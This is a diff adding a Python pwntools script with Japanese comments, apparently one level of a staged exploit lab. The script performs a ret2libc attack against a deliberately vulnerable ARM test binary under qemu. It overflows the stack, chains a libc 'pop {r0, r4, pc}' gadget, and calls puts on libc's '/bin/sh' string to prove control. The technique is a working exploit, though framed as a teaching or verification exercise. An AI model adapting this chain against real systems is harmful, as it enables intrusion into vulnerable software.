@@ -1,0 +1,66 @@
+"""NX を回避して libc を呼ぶ（Lv4）。
+
+Lv3 では「スタック上のコードを走らせる」形が NX で止まった。ここではスタックを
+実行せず、**libc の中の命令**へ戻す（ret2libc）。
+
+- ガジェット: libc 内の `pop {r0, r4, pc}`（オフセット `0x723f4`。実行時に libc から探す）
+- 呼ぶ関数: `puts` に libc 内の `/bin/sh` のアドレスを渡す → `/bin/sh` が出力される
+- 証拠: 出力に `/bin/sh` が出ること。**ペイロードには文字列を入れていない**
+  （入っているのはアドレスの4バイトだけ）ので、題材の `printf("%s\n", buf)` の
+  echo では出せない = 偽陽性にならない
+- libc のベースは `/proc/<pid>/maps` から取る（qemu はゲストを自分に写すので読める。
+  実測では固定の `0x40860000` だが、焼き込むと環境が変わったときに黙って壊れる）
+- すべてのアドレスは4バイトに空白（0x09-0x0d, 0x20）を含まないことを確認する。
+  含む場合は `scanf("%s")` が切れるので段階として FAIL にする
+
+**ARM の落とし穴**: `pop {…, pc}` で関数へ「飛ぶ」と `lr` は直前の値のままなので、
+その関数が `pop {…, pc}` で戻るときの戻り先は**ゴミ**になる（x86 のようにスタック上の
+次のアドレスへは戻らない）。だから「puts の後に exit(7)」のような多段のチェーンは、
+`lr` を設定できるガジェットが要る。libc には `pop {r0, lr, pc}` 系が無いことを
+5 通り探して確認済み（`pop {r0,r4,pc}` だけがある）。ここでは1回呼んで出力を証拠にし、
+そのあとは落ちるに任せる。
+"""
+from .common import *  # noqa: F401,F403
+
+MARKER = b"PWNED_ARMHF_LV4"
+GADGET_POP_R0_R4_PC = bytes.fromhex("1180bde8")     # pop {r0, r4, pc}
+
+
+def run() -> bool:
+    libc = libc_elf()
+    gadget_off = find_gadget(GADGET_POP_R0_R4_PC)
+    puts_off = libc.symbols["puts"]
+
+    # /bin/sh の文字列は libc の中にある（ペイロードには入れない）
+    with open(LIBC_PATH, "rb") as fp:
+        sh_off = fp.read().find(b"/bin/sh\x00")
+    if sh_off < 0:
+        log.failure("libc に /bin/sh が無い")
+        return False
+
+    io = spawn("hello_armhf_nx")
+    base = libc_base(io.pid)
+    gadget, sh, puts = base + gadget_off, base + sh_off, base + puts_off
+    log.info(f"libc base = {base:#x} gadget = {gadget:#x} puts = {puts:#x} /bin/sh = {sh:#x}")
+
+    for name, addr in (("gadget", gadget), ("puts", puts), ("/bin/sh", sh)):
+        if not clean_addr(addr):
+            log.failure(f"{name} のアドレス {addr:#x} に scanf が切るバイトが入っている")
+            io.close()
+            return False
+
+    # 260 バイトで lr を奪い、libc の pop {r0, r4, pc} へ。
+    #   r0 = /bin/sh, r4 = 0, pc = puts
+    payload = flat(b"A" * OFF_PC, p32(gadget), p32(sh), p32(0), p32(puts))
+    io.sendline(payload)
+    io.shutdown("send")
+    out = io.recvall(timeout=8)
+    rc = io.poll()
+    io.close()
+
+    if b"/bin/sh" not in out:
+        log.failure(f"puts が呼ばれていない（rc={rc}）: {out[-120:]!r}")
+        return False
+    log.info(f"puts('/bin/sh') が出力された（rc={rc}。チェーンは lr が無いのでここで終わる）")
+    print(MARKER.decode())
+    return True
